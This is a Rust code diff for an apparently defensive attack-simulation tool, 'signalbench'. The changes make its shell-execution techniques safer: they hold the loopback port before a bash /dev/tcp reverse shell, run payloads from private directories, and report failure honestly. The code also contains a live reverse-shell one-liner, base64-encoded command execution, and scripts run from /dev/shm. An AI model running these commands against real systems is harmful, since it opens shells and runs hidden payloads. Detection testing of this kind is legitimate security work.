@@ -2,14 +2,27 @@
 // SPDX-License-Identifier: AGPL-3.0-or-later
 
 use crate::config::TechniqueConfig;
-use crate::techniques::{AttackTechnique, SimulationResult, Technique, TechniqueParameter};
+use crate::techniques::{AttackTechnique, Matrix, SimulationResult, Technique, TechniqueParameter};
 use crate::techniques::{CleanupFuture, ExecuteFuture};
 use async_trait::async_trait;
 use log::{info, warn};
-use std::fs::{self, File};
 use std::io::Write;
-use std::path::Path;
-use tokio::process::Command;
+use std::time::Duration;
+use crate::utils::bounded::Command;
+use crate::utils::run_files::{param, remove_artifacts, RunFiles};
+
+/// Hold 127.0.0.1:`port` for as long as the result lives, bound but not
+/// listening: a connection to it is refused, and no other user can listen
+/// there.  Err when something already does -- a loopback reverse shell must
+/// never reach it: whoever listens gets a shell as the user running
+/// signalbench, which is root on most runs.
+fn hold_loopback_port(port: u16) -> Result<tokio::net::TcpSocket, String> {
+    let socket = tokio::net::TcpSocket::new_v4().map_err(|e| e.to_string())?;
+    socket
+        .bind(std::net::SocketAddr::from(([127, 0, 0, 1], port)))
+        .map_err(|e| format!("127.0.0.1:{port} is in use ({e})"))?;
+    Ok(socket)
+}
 
 pub struct CommandLineInterface {}
 
@@ -40,29 +53,18 @@ impl AttackTechnique for CommandLineInterface {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .unwrap_or(&"/tmp/signalbench_shell_log".to_string())
-                .clone();
-
-            let listener_port = config
-                .parameters
-                .get("listener_port")
-                .unwrap_or(&"4444".to_string())
-                .clone();
-
-            let mut artifacts = vec![log_file.clone()];
-            let shm_payload = "/dev/shm/signalbench_payload.sh".to_string();
-            let encoded_output = "/tmp/signalbench_encoded_output".to_string();
-
-            artifacts.push(shm_payload.clone());
-            artifacts.push(encoded_output.clone());
+            const DEFAULT_LOG: &str = "/tmp/signalbench_shell_log";
+            let requested_log = param(config, "log_file");
+            let listener_port = param(config, "listener_port").unwrap_or_else(|| "4444".to_string());
+            let listener_port: u16 = listener_port
+                .parse()
+                .map_err(|_| format!("listener_port must be 1-65535, not '{listener_port}'"))?;
 
             if dry_run {
                 info!("[DRY RUN] Would execute shell techniques:");
@@ -76,14 +78,19 @@ impl AttackTechnique for CommandLineInterface {
                     message:
                         "DRY RUN: Would execute shell techniques with REAL suspicious commands"
                             .to_string(),
-                    artifacts,
+                    artifacts: vec![requested_log.unwrap_or_else(|| DEFAULT_LOG.to_string())],
                     cleanup_required: false,
                 });
             }
 
-            // Create detailed log file
-            let mut log =
-                File::create(&log_file).map_err(|e| format!("Failed to create log file: {e}"))?;
+            // Everything this run writes and runs is in directories of its
+            // own: one in /tmp, one in the memory-backed /dev/shm.
+            let mut run = RunFiles::new();
+            let work_dir = run.dir(None, "/tmp/signalbench_shell")?;
+            let shm_dir = run.dir(None, "/dev/shm/signalbench")?;
+            let shm_payload = format!("{shm_dir}/signalbench_payload.sh");
+            let encoded_output = format!("{work_dir}/signalbench_encoded_output");
+            let (_, mut log) = run.log(requested_log.as_deref(), DEFAULT_LOG)?;
 
             writeln!(
                 log,
@@ -114,11 +121,23 @@ impl AttackTechnique for CommandLineInterface {
                 .map_err(|e| format!("Failed to write to log file: {e}"))?;
 
             info!("Executing reverse shell attempt to localhost:{listener_port}");
-            let reverse_shell_cmd = format!("bash -i >& /dev/tcp/127.0.0.1/{listener_port} 0>&1");
-            let output = Command::new("/bin/bash")
-                .args(["-c", &reverse_shell_cmd])
-                .output()
-                .await;
+            // The port is held while bash connects: were another local user
+            // listening there, the shell would be theirs.
+            let output = match hold_loopback_port(listener_port) {
+                Ok(_held) => {
+                    let reverse_shell_cmd =
+                        format!("bash -i >& /dev/tcp/127.0.0.1/{listener_port} 0>&1");
+                    Command::new("/bin/bash")
+                        .args(["-c", &reverse_shell_cmd])
+                        .limit(Duration::from_secs(10))
+                        .output()
+                        .await
+                }
+                Err(e) => {
+                    warn!("Reverse shell attempt skipped: {e}");
+                    Err(std::io::Error::other(format!("skipped: {e}")))
+                }
+            };
 
             match output {
                 Ok(output) => {
@@ -143,10 +162,16 @@ impl AttackTechnique for CommandLineInterface {
             writeln!(log, "=== [2] BASE64-ENCODED COMMAND EXECUTION ===")
                 .map_err(|e| format!("Failed to write to log file: {e}"))?;
 
-            let encoded_cmd = "ZWNobyAnU2lnbmFsQmVuY2ggQmFzZTY0IFBheWxvYWQgRXhlY3V0ZWQnID4gL3RtcC9zaWduYWxiZW5jaF9lbmNvZGVkX291dHB1dDsgd2hvYW1pOyBpZA==";
+            let plain_cmd = format!(
+                "echo 'SignalBench Base64 Payload Executed' > {encoded_output}; whoami; id"
+            );
+            let encoded_cmd = {
+                use base64::Engine;
+                base64::engine::general_purpose::STANDARD.encode(&plain_cmd)
+            };
             writeln!(log, "Encoded payload: {encoded_cmd}")
                 .map_err(|e| format!("Failed to write to log file: {e}"))?;
-            writeln!(log, "Decoded: echo 'SignalBench Base64 Payload Executed' > /tmp/signalbench_encoded_output; whoami; id")
+            writeln!(log, "Decoded: {plain_cmd}")
                 .map_err(|e| format!("Failed to write to log file: {e}"))?;
             writeln!(log, "Timestamp: {}", chrono::Local::now().to_rfc3339())
                 .map_err(|e| format!("Failed to write to log file: {e}"))?;
@@ -211,11 +236,7 @@ echo "Process: $$"
 ps aux | grep -E '(bash|sh)' | head -5
 "#;
 
-            let mut payload_file =
-                File::create(&shm_payload).map_err(|e| format!("Failed to create payload: {e}"))?;
-            payload_file
-                .write_all(payload_content.as_bytes())
-                .map_err(|e| format!("Failed to write payload: {e}"))?;
+            run.script(&shm_payload, payload_content)?;
 
             writeln!(log, "Payload created: {shm_payload}")
                 .map_err(|e| format!("Failed to write to log file: {e}"))?;
@@ -269,8 +290,6 @@ ps aux | grep -E '(bash|sh)' | head -5
                 .map_err(|e| format!("Failed to write to log file: {e}"))?;
             writeln!(log).map_err(|e| format!("Failed to write to log file: {e}"))?;
 
-            artifacts.push(format!("{shm_payload}_curl"));
-
             // Summary
             writeln!(log, "=== EXECUTION SUMMARY ===")
                 .map_err(|e| format!("Failed to write to log file: {e}"))?;
@@ -301,7 +320,7 @@ ps aux | grep -E '(bash|sh)' | head -5
                 technique_id: self.info().id,
                 success: true,
                 message: "Successfully executed shell techniques: reverse shell attempt, base64 payloads, process chains, /dev/shm operations".to_string(),
-                artifacts,
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -311,26 +330,14 @@ ps aux | grep -E '(bash|sh)' | head -5
         Box::pin(async move {
             info!("Cleaning up shell execution artifacts");
 
-            // Kill any spawned bash processes from our payload executions (not the parent signalbench process)
-            // This specifically targets bash processes running from /dev/shm
-            let _ = Command::new("pkill")
-                .args(["-f", "/dev/shm/signalbench"])
-                .status()
-                .await;
-
-            // Small delay to ensure processes are terminated
-            tokio::time::sleep(tokio::time::Duration::from_millis(100)).await;
-
-            // Remove all artifacts
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    match fs::remove_file(artifact) {
-                        Ok(_) => info!("Removed artifact: {artifact}"),
-                        Err(e) => warn!("Failed to remove artifact {artifact}: {e}"),
-                    }
-                }
+            // Kill what this run's payloads may have left running, by the
+            // run's own /dev/shm directory (never by a pattern another
+            // user's processes, or another run's, could match).
+            for dir in artifacts.iter().filter(|a| a.starts_with("/dev/shm/signalbench_")) {
+                let _ = Command::new("pkill").args(["-f", dir]).status().await;
             }
-
+            tokio::time::sleep(Duration::from_millis(100)).await;
+            remove_artifacts(artifacts)?;
             info!("Cleanup complete - all processes terminated and artifacts removed");
             Ok(())
         })
@@ -378,22 +385,16 @@ impl AttackTechnique for ScriptExecution {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            let script_file = config
-                .parameters
-                .get("script_file")
-                .unwrap_or(&"/tmp/signalbench_recon.py".to_string())
-                .clone();
-
-            let log_file = config
-                .parameters
-                .get("log_file")
-                .unwrap_or(&"/tmp/signalbench_recon_log.txt".to_string())
-                .clone();
+            const DEFAULT_SCRIPT: &str = "/tmp/signalbench_recon.py";
+            const DEFAULT_LOG: &str = "/tmp/signalbench_recon_log.txt";
+            let requested_script = param(config, "script_file");
+            let requested_log = param(config, "log_file");
 
             let listener_port = config
                 .parameters
@@ -414,7 +415,36 @@ impl AttackTechnique for ScriptExecution {
                 .next()
                 .unwrap_or("unknown")
                 .to_string();
-            let recon_report = format!("/tmp/signalbench_python_recon_{session_id}.txt");
+
+            // The script, its log and its report: this run's own files (a dry
+            // run makes none of them)
+            let mut run = RunFiles::new();
+            let (script_file, log_file, recon_report) = if dry_run {
+                (
+                    requested_script.clone().unwrap_or_else(|| DEFAULT_SCRIPT.to_string()),
+                    requested_log.clone().unwrap_or_else(|| DEFAULT_LOG.to_string()),
+                    format!("/tmp/signalbench_python_recon_{session_id}.txt"),
+                )
+            } else {
+                let dir = run.dir(None, "/tmp/signalbench_recon")?;
+                let script = run.claim(
+                    requested_script.as_deref().unwrap_or(&format!("{dir}/signalbench_recon.py")),
+                )?;
+                let log = run.claim(
+                    requested_log.as_deref().unwrap_or(&format!("{dir}/signalbench_recon_log.txt")),
+                )?;
+                drop(run.create(&log)?);
+                let report = format!("{dir}/signalbench_python_recon_{session_id}.txt");
+                (script, log, report)
+            };
+            let listener_port: u16 = listener_port
+                .parse()
+                .map_err(|_| format!("listener_port must be 1-65535, not '{listener_port}'"))?;
+            let listener_timeout: u64 = listener_timeout
+                .parse()
+                .ok()
+                .filter(|t| *t <= 300)
+                .ok_or_else(|| format!("listener_timeout must be 0-300 seconds, not '{listener_timeout}'"))?;
 
             // Create Python reconnaissance script with persistent listener and proc enumeration
             let script_content = format!(
@@ -878,11 +908,7 @@ if __name__ == "__main__":
             }
 
             // Create the script file
-            let mut file = File::create(&script_file)
-                .map_err(|e| format!("Failed to create reconnaissance script: {e}"))?;
-
-            file.write_all(script_content.as_bytes())
-                .map_err(|e| format!("Failed to write reconnaissance script: {e}"))?;
+            run.script(&script_file, &script_content)?;
 
             // Make the script executable
             let status = Command::new("chmod")
@@ -902,10 +928,12 @@ if __name__ == "__main__":
             // -> python3 rather than signalbench -> python3 directly. Real
             // attackers invariably invoke Python through a shell; behavioural
             // rules calibrated on Linux endpoints expect that lineage.
-            let shell_command = format!("python3 {script_file}");
+            // -I: python imports nothing from the script's directory.
+            let shell_command = format!("python3 -I {script_file}");
             let output = Command::new("/bin/sh")
                 .arg("-c")
                 .arg(&shell_command)
+                .limit(Duration::from_secs(listener_timeout + 90))
                 .output()
                 .await
                 .map_err(|e| format!("Failed to execute reconnaissance script: {e}"))?;
@@ -991,7 +1019,7 @@ if __name__ == "__main__":
                 technique_id: self.info().id,
                 success: output.status.success(),
                 message: success_msg,
-                artifacts: vec![script_file, log_file, recon_report],
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -999,18 +1027,80 @@ if __name__ == "__main__":
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    match fs::remove_file(artifact) {
-                        Ok(_) => info!("Removed artifact: {artifact}"),
-                        Err(e) => warn!("Failed to remove artifact {artifact}: {e}"),
-                    }
-                }
-            }
-            Ok(())
+            remove_artifacts(artifacts)
         })
     }
 }
+/// ETXTBSY can still hit an exec briefly if another thread forked while the
+/// script's write handle was open (the child holds the fd until its own
+/// exec); retry a few times before giving up.
+const ETXTBSY_RETRIES: u32 = 5;
+
+/// Run a script `RunFiles::script` made: written, closed and 0700.
+async fn exec_script(path: &str) -> std::io::Result<std::process::Output> {
+    let mut tries = 0;
+    loop {
+        match Command::new(path).limit(Duration::from_secs(60)).output().await {
+            Err(e) if e.raw_os_error() == Some(libc::ETXTBSY) && tries < ETXTBSY_RETRIES => {
+                tries += 1;
+                tokio::time::sleep(Duration::from_millis(50)).await;
+            }
+            r => return r,
+        }
+    }
+}
+
+/// Result for T1059.004.001: success only when the scripts actually ran.
+fn uncommon_commands_outcome(
+    started: usize,
+    total: usize,
+    last_error: Option<&str>,
+) -> (bool, String) {
+    if started == 0 {
+        (
+            false,
+            format!(
+                "None of the {total} uncommon remote shell commands could be executed: {}",
+                last_error.unwrap_or("no command started")
+            ),
+        )
+    } else if started < total {
+        (
+            true,
+            format!(
+                "[PARTIAL] Executed {started} of {total} uncommon remote shell commands (last error: {})",
+                last_error.unwrap_or("unknown")
+            ),
+        )
+    } else {
+        (
+            true,
+            format!("Successfully executed {total} uncommon remote shell commands"),
+        )
+    }
+}
+
+/// Make one uncommon command in the run's directory.  The same name can be
+/// drawn twice: the second has a subdirectory of its own, and the program's
+/// name stays as it is.
+fn stage_uncommon_command(
+    run: &mut RunFiles,
+    cmd_dir: &str,
+    idx: usize,
+    cmd_name: &str,
+    script: &str,
+) -> Result<String, String> {
+    let mut path = format!("{cmd_dir}/{cmd_name}");
+    if std::path::Path::new(&path).exists() {
+        let dir = run.dir(Some(&format!("{cmd_dir}/{idx}")), cmd_dir)?;
+        path = format!("{dir}/{cmd_name}");
+    }
+    run.script(&path, script)?;
+    Ok(path)
+}
+
+const UNCOMMON_DEFAULT_LOG: &str = "/tmp/signalbench_uncommon_cmds";
+
 pub struct UncommonRemoteShellCommands {}
 
 #[async_trait]
@@ -1019,7 +1109,7 @@ impl AttackTechnique for UncommonRemoteShellCommands {
         Technique {
             id: "T1059.004.001".to_string(),
             name: "Uncommon Remote Shell Commands".to_string(),
-            description: "Generates telemetry for uncommon command execution patterns with suspicious command names".to_string(),
+            description: "Generates telemetry for uncommon command execution patterns with suspicious command names: shell scripts named signalbench_backdoor, signalbench_rootkit and the like, made in a private directory under /tmp and run from it".to_string(),
             category: "execution".to_string(),
             parameters: vec![
                 TechniqueParameter {
@@ -1032,7 +1122,7 @@ impl AttackTechnique for UncommonRemoteShellCommands {
                     name: "log_file".to_string(),
                     description: "File to save command execution log to".to_string(),
                     required: false,
-                    default: Some("/tmp/signalbench_uncommon_cmds".to_string()),
+                    default: Some(UNCOMMON_DEFAULT_LOG.to_string()),
                 },
             ],
             detection: "Monitor for execution of uncommon binaries with suspicious names indicating potential remote access tools".to_string(),
@@ -1040,6 +1130,7 @@ impl AttackTechnique for UncommonRemoteShellCommands {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -1053,11 +1144,7 @@ impl AttackTechnique for UncommonRemoteShellCommands {
             .parse()
             .unwrap_or(5);
 
-        let log_file = config
-            .parameters
-            .get("log_file")
-            .unwrap_or(&"/tmp/signalbench_uncommon_cmds".to_string())
-            .clone();
+        let requested_log = param(config, "log_file");
 
         // Scary-sounding command suffixes for simulation
         let scary_suffixes = vec![
@@ -1088,37 +1175,33 @@ impl AttackTechnique for UncommonRemoteShellCommands {
         let mut command_list = Vec::new();
         for _ in 0..command_count {
             let suffix = scary_suffixes.choose(&mut rng).unwrap_or(&"backdoor");
-            let cmd_name = format!("signalbench_{suffix}");
-            let cmd_path = format!("/tmp/{cmd_name}");
-            command_list.push((cmd_name, cmd_path));
+            command_list.push(format!("signalbench_{suffix}"));
         }
 
         Box::pin(async move {
-            let mut artifacts = vec![log_file.clone()];
-
             if dry_run {
-                let cmd_names: Vec<String> =
-                    command_list.iter().map(|(name, _)| name.clone()).collect();
                 info!(
                     "[DRY RUN] Would execute uncommon commands: {}",
-                    cmd_names.join(", ")
+                    command_list.join(", ")
                 );
                 info!("[DRY RUN] Would resolve sinkhole.signalbench.sigre.xyz (fallback 198.135.184.22); on fallback, traffic is unidirectional (send-only)");
                 return Ok(SimulationResult {
                     technique_id: self.info().id,
                     success: true,
                     message: format!("DRY RUN: Would execute {command_count} uncommon commands; network targets resolve sinkhole.signalbench.sigre.xyz (fallback 198.135.184.22)"),
-                    artifacts: vec![log_file],
+                    artifacts: vec![requested_log.unwrap_or_else(|| UNCOMMON_DEFAULT_LOG.to_string())],
                     cleanup_required: false,
                 });
             }
 
             let sinkhole_ip = crate::techniques::resolve_sinkhole_ip().await;
-            let is_fallback = sinkhole_ip == crate::techniques::SINKHOLE_IP_FALLBACK;
 
-            // Create the log file
-            let mut log =
-                File::create(&log_file).map_err(|e| format!("Failed to create log file: {e}"))?;
+            // The scripts are root's to run: in a directory of this run's
+            // own, never /tmp/signalbench_backdoor (rc safety S19: made by
+            // another user first, that file stayed theirs, and ran as root).
+            let mut run = RunFiles::new();
+            let cmd_dir = run.dir(None, "/tmp/signalbench_uncommon_commands")?;
+            let (_, mut log) = run.log(requested_log.as_deref(), UNCOMMON_DEFAULT_LOG)?;
 
             writeln!(log, "=== SignalBench Uncommon Remote Shell Commands ===")
                 .map_err(|e| format!("Failed to write to log file: {e}"))?;
@@ -1129,7 +1212,9 @@ impl AttackTechnique for UncommonRemoteShellCommands {
             writeln!(log).map_err(|e| format!("Failed to write to log file: {e}"))?;
 
             // Create and execute each uncommon command
-            for (cmd_name, cmd_path) in &command_list {
+            let mut started = 0usize;
+            let mut last_error: Option<String> = None;
+            for (idx, cmd_name) in command_list.iter().enumerate() {
                 writeln!(log, "=== Executing: {cmd_name} ===")
                     .map_err(|e| format!("Failed to write to log file: {e}"))?;
 
@@ -1155,65 +1240,59 @@ echo 'Network telemetry generation complete'
                     sinkhole_ip
                 );
 
-                let mut script_file = File::create(cmd_path)
-                    .map_err(|e| format!("Failed to create command script: {e}"))?;
+                // Write the script and CLOSE it before it is executed: Linux
+                // refuses to exec an inode that still has an open writer
+                // (ETXTBSY), which made every exec here fail while the
+                // technique reported success (val110 IE-1).
+                let cmd_path =
+                    stage_uncommon_command(&mut run, &cmd_dir, idx, cmd_name, &script_content)?;
 
-                script_file
-                    .write_all(script_content.as_bytes())
-                    .map_err(|e| format!("Failed to write command script: {e}"))?;
-
-                // Make it executable
-                let _ = Command::new("chmod").args(["+x", cmd_path]).status().await;
+                // Make it executable (the chmod exec is part of the telemetry;
+                // the file is already 0700)
+                let _ = Command::new("chmod").args(["+x", &cmd_path]).status().await;
 
                 // Execute the uncommon command
                 info!("Executing uncommon command: {cmd_name}");
-                if is_fallback {
-                    // Run via spawn_blocking so the tokio executor is not blocked; await
-                    // completion for deterministic telemetry emission but discard exit code
-                    // (the script already uses || true on each network line).
-                    let cmd_path_owned = cmd_path.to_owned();
-                    let _ = tokio::task::spawn_blocking(move || {
-                        let _ = std::process::Command::new(&cmd_path_owned).output();
-                    })
-                    .await;
-                } else {
-                    let output = Command::new(cmd_path).output().await;
-                    match output {
-                        Ok(output) => {
-                            writeln!(log, "Exit Code: {}", output.status.code().unwrap_or(-1))
+                let output = exec_script(&cmd_path).await;
+                match output {
+                    Ok(output) => {
+                        started += 1;
+                        writeln!(log, "Exit Code: {}", output.status.code().unwrap_or(-1))
+                            .map_err(|e| format!("Failed to write to log file: {e}"))?;
+                        writeln!(log, "Output:")
+                            .map_err(|e| format!("Failed to write to log file: {e}"))?;
+                        log.write_all(&output.stdout)
+                            .map_err(|e| format!("Failed to write to log file: {e}"))?;
+                        if !output.stderr.is_empty() {
+                            writeln!(log, "Stderr:")
                                 .map_err(|e| format!("Failed to write to log file: {e}"))?;
-                            writeln!(log, "Output:")
-                                .map_err(|e| format!("Failed to write to log file: {e}"))?;
-                            log.write_all(&output.stdout)
-                                .map_err(|e| format!("Failed to write to log file: {e}"))?;
-                            if !output.stderr.is_empty() {
-                                writeln!(log, "Stderr:")
-                                    .map_err(|e| format!("Failed to write to log file: {e}"))?;
-                                log.write_all(&output.stderr)
-                                    .map_err(|e| format!("Failed to write to log file: {e}"))?;
-                            }
-                        }
-                        Err(e) => {
-                            writeln!(log, "Error executing command: {e}")
+                            log.write_all(&output.stderr)
                                 .map_err(|e| format!("Failed to write to log file: {e}"))?;
                         }
+                    }
+                    Err(e) => {
+                        warn!("Could not execute {cmd_path}: {e}");
+                        last_error = Some(e.to_string());
+                        writeln!(log, "Error executing command: {e}")
+                            .map_err(|e| format!("Failed to write to log file: {e}"))?;
                     }
                 }
 
                 writeln!(log).map_err(|e| format!("Failed to write to log file: {e}"))?;
-
-                artifacts.push(cmd_path.clone());
             }
 
-            info!("Executed {command_count} uncommon remote shell commands");
+            info!("Executed {started}/{command_count} uncommon remote shell commands");
+            let (success, message) = uncommon_commands_outcome(
+                started,
+                command_count,
+                last_error.as_deref(),
+            );
 
             Ok(SimulationResult {
                 technique_id: self.info().id,
-                success: true,
-                message: format!(
-                    "Successfully executed {command_count} uncommon remote shell commands"
-                ),
-                artifacts,
+                success,
+                message,
+                artifacts: run.finish(),
                 cleanup_required: true,
             })
         })
@@ -1221,15 +1300,106 @@ echo 'Network telemetry generation complete'
 
     fn cleanup<'a>(&'a self, artifacts: &'a [String]) -> CleanupFuture<'a> {
         Box::pin(async move {
-            for artifact in artifacts {
-                if Path::new(artifact).exists() {
-                    match fs::remove_file(artifact) {
-                        Ok(_) => info!("Removed artifact: {artifact}"),
-                        Err(e) => warn!("Failed to remove artifact {artifact}: {e}"),
-                    }
-                }
-            }
-            Ok(())
+            remove_artifacts(artifacts)
         })
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    /// val110 IE-1: the script was exec'd while File::create's handle was
+    /// still open, so every exec failed with ETXTBSY.  A script the run made
+    /// can be executed straight away.
+    #[tokio::test]
+    async fn a_written_script_executes_at_once() {
+        let mut run = RunFiles::new();
+        let dir = run.dir(None, "/tmp/signalbench_exec_test").unwrap();
+        for i in 0..5 {
+            let path = format!("{dir}/signalbench_beacon{i}");
+            run.script(&path, "#!/bin/sh\necho ran-$1\n").unwrap();
+            let out = exec_script(&path).await.expect("the exec must not hit ETXTBSY");
+            assert!(out.status.success());
+            assert_eq!(String::from_utf8_lossy(&out.stdout), "ran-\n");
+        }
+    }
+
+    /// `bash -i >& /dev/tcp/127.0.0.1/4444` as root gives whoever listens
+    /// there a root shell: the port is held so nobody can, and one that is
+    /// taken is never connected to.
+    #[tokio::test]
+    async fn the_loopback_reverse_shell_can_reach_nobody() {
+        let held = hold_loopback_port(0).unwrap();
+        let addr = held.local_addr().unwrap();
+        assert!(std::net::TcpListener::bind(addr).is_err(), "another listener took the held port");
+        assert!(std::net::TcpListener::bind(("0.0.0.0", addr.port())).is_err());
+        let e = tokio::net::TcpStream::connect(addr).await.unwrap_err();
+        assert_eq!(e.kind(), std::io::ErrorKind::ConnectionRefused);
+        drop(held);
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        assert!(hold_loopback_port(listener.local_addr().unwrap().port()).is_err());
+        let any = std::net::TcpListener::bind("0.0.0.0:0").unwrap();
+        assert!(hold_loopback_port(any.local_addr().unwrap().port()).is_err());
+    }
+
+    /// With a listener on the port the shell technique makes no connection,
+    /// and its files are its own and gone after cleanup.
+    #[tokio::test]
+    async fn the_shell_technique_gives_a_local_listener_nothing() {
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        listener.set_nonblocking(true).unwrap();
+        let port = listener.local_addr().unwrap().port().to_string();
+        let temp = tempfile::tempdir().unwrap();
+        let log = temp.path().join("shell.log");
+        let mut config = TechniqueConfig::default();
+        config.parameters.insert("listener_port".into(), port);
+        config.parameters.insert("log_file".into(), log.to_string_lossy().into_owned());
+        let t = CommandLineInterface {};
+        let r = t.execute(&config, false).await.unwrap();
+        assert!(listener.accept().is_err(), "a shell was offered to the listener");
+        let text = std::fs::read_to_string(&log).unwrap();
+        assert!(text.contains("skipped"), "{text}");
+        assert!(text.contains("Suspicious payload executed from /dev/shm"), "{text}");
+        t.cleanup(&r.artifacts).await.unwrap();
+        for a in &r.artifacts {
+            assert!(!std::path::Path::new(a).exists(), "{a} left");
+        }
+    }
+
+    /// rc safety S19: /tmp/signalbench_<suffix> made by another user first
+    /// stayed theirs, and ran as root.
+    #[tokio::test]
+    async fn uncommon_commands_run_from_a_private_directory() {
+        use std::os::unix::fs::PermissionsExt;
+        let mut run = RunFiles::new();
+        let dir = run.dir(None, "/tmp/signalbench_uncommon_commands").unwrap();
+        let mode = |p: &str| std::fs::symlink_metadata(p).unwrap().permissions().mode() & 0o777;
+        for idx in 0..3 {
+            let script = "#!/bin/sh\necho $0\n";
+            let path = stage_uncommon_command(&mut run, &dir, idx, "signalbench_backdoor", script).unwrap();
+            assert!(path.starts_with("/tmp/signalbench_uncommon_commands_"), "{path}");
+            assert!(path.ends_with("/signalbench_backdoor"), "{path}");
+            assert_eq!(mode(&path), 0o700);
+            assert_eq!(mode(std::path::Path::new(&path).parent().unwrap().to_str().unwrap()), 0o700);
+            let out = exec_script(&path).await.unwrap();
+            assert_eq!(String::from_utf8_lossy(&out.stdout).trim(), path);
+        }
+        // one planted in the directory's place is never used
+        let planted = format!("{dir}/signalbench_rootkit");
+        std::os::unix::fs::symlink("/bin/true", &planted).unwrap();
+        let path = stage_uncommon_command(&mut run, &dir, 9, "signalbench_rootkit", "#!/bin/sh\n").unwrap();
+        assert_ne!(path, planted);
+    }
+
+    #[test]
+    fn success_requires_a_script_that_ran() {
+        let (ok, msg) = uncommon_commands_outcome(0, 5, Some("Text file busy (os error 26)"));
+        assert!(!ok, "no script started must not be a success: {msg}");
+        assert!(msg.contains("Text file busy"));
+        let (ok, msg) = uncommon_commands_outcome(3, 5, Some("x"));
+        assert!(ok && msg.starts_with("[PARTIAL]"), "{msg}");
+        let (ok, msg) = uncommon_commands_outcome(5, 5, None);
+        assert!(ok && msg.starts_with("Successfully executed 5"), "{msg}");
     }
 }
